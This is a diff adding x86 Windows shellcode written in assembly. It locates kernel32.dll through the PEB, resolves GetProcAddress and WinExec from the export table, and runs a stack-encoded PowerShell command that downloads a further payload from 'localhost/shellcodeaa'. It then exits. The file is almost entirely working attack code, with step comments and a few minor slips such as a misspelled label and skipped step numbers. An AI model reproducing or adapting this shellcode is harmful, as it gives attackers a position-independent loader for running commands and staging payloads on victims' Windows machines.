@@ -1,0 +1,110 @@
+; Step 1: Find the kernel32.dll's base
+find_kernerl32:
+  xor ecx, ecx              ; Zero out ECX
+  add ecx, 0x30             ; ECX = 0x00000030
+  mov eax, fs:[ecx]         ; EAX = pPEB
+  mov eax, [eax + 0xc]      ; EAX = pPEB->Ldr
+  mov esi, [eax + 0x14]     ; ESI = pPEB->Ldr.InMemoryOrderModuleList.Flink - Module1  
+  lodsd                     ; EAX = pPEB->Ldr.InMemoryOrderModuleList.Flink - Module2
+  xchg eax, esi             ; ESI = EAX 
+  lodsd                     ; EAX = pPEB->Ldr.InMemoryOrderModuleList.Flink - Module3 (kernel32.dll)
+  mov ebx, [eax + 0x10]     ; EBX = kernel32.dll's base
+
+  ; At this point we have:
+  ; EBX = Kernel32.dll's base address
+
+; Step 2: Locate the export table inside kernel32.dll
+  mov edx, [ebx + 0x3c]     ; EDX = DOS->e_lfanew - offset to PE headers
+  add edx, ebx              ; EDX = PE headers start
+  mov edx, [edx + 0x78]     ; EDX = Export table offset
+  add edx, ebx              ; EDX = Export table
+  mov esi, [edx + 0x20]     ; ESI = Names table offset
+  add esi, ebx              ; ESI = Names table
+  xor ecx, ecx              ; ECX = 0
+
+; At this point we have:
+; EBX = kernel32.dll's base address
+; ESI = AddressOfNames table base address
+; EDX = ExportDirectory start address
+
+; Step 3: Find the index of GetProcAddress
+get_function:
+  inc ecx                               ; ECX = 1
+  lodsd                                 ; EAX = offset to the first entry in the Names table
+  add eax, ebx                          ; EAX = VA of the first entry in the Names table
+  cmp dword ptr[eax], 0x50746547        ; GetP  ->  0x50746547 = PteG (little endian)
+  jnz get_function                      ; 
+  cmp dword ptr[eax + 0x4], 0x41636f72  ; rocA  ->  0x41636f72 = Acor
+  jnz get_function                      ; 
+  cmp dword ptr[eax + 0x8], 0x65726464  ; ddre ->  0x65726464 = erdd
+  jnz get_function                      ;
+
+  ; At this point we have:
+  ; EBX = kernel32.dll's base address
+  ; ESI = AddressOfNames table base address
+  ; ECX = GetProcAddress's index in the Names table
+  ; EDX = ExportDirectory start address
+
+; Step 4: Get the address of GetProcAddress
+  mov esi, [edx + 0x24]                 ; ESI = Offset to ordinals table
+  add esi, ebx                          ; ESI = Ordinals table
+  mov cx, [esi + ecx*2]                 ; CX = GPA's ordinal
+  dec ecx                               ; ECX = ECX - 1
+  mov esi, [edx + 0x1c]                 ; ESI = Offset to addresses table
+  add esi, ebx                          ; ESI = Addresses table
+  mov edx, [esi + ecx * 4]              ; EDX = Offset to the searched function's address
+  add edx, ebx                          ; EDX = GetProcAddress
+
+  ; At this point we have:
+  ; EDX = GetProcAddress
+  ; EBX = kernel32.dll's base address
+
+; Step 7: Resolve WinExec
+  push edx                              ; Save GetProcAddress
+  mov esi, 0x61636578                   ; xeca
+  push esi
+  sub dword ptr [esp + 0x3], 0x61       ; remove "a"
+  push 0x456e6957                       ; WinE
+  push esp                              ; WinExec pointer
+  push ebx                              ; kernel32.dll
+  call edx                              ; GetProcAddress(kernel32.dll, "WinExec")
+
+; Step 8: Call WinExec
+  add esp, 0x8                           ; ESP = ESP + 8
+  xor ecx, ecx
+  ; Start                               ; Command to execute
+  push ecx
+  push 0x61616564                        
+  push 0x6f636c6c
+  push 0x6568732f
+  push 0x74736f68
+  push 0x6c61636f
+  push 0x6c207465
+  push 0x67772063
+  push 0x2d206578
+  push 0x652e6c6c
+  push 0x65687372
+  push 0x65776f70                       ; powershell.exe -c wget localhost/shellcodeaa
+  ; End
+  mov edi, esp                          ; Save ESP
+  inc ecx                               ; ECX = 1
+  push ecx                              ; WinExec - uCmdShow = 1
+  push edi                              ; Pointer to WinExec - lpCmdLine
+  call eax                              ; WinExec(L, 1)
+
+; Step 9: Resolve ExitProcess and call it
+  add esp, 0x30                         ; Clean the stack, adjust accordingly
+  pop edx                               ; GetProcAddress
+  mov ecx, 0x61737365                   ; 
+  push ecx                              ; 
+  sub dword ptr [esp + 0x3], 0x61       ; 
+  push 0x636f7250                       ; 
+  push 0x74697845                       ; 
+  push esp                              ; 
+  push ebx                              ; 
+  call edx                              ; GetProcAddress(kernel32.dll, "ProcessExit")
+
+; Call it
+  xor ecx, ecx                          ; ECX = 0
+  push ecx                              ;
+  call eax                              ; ExitProcess(0)
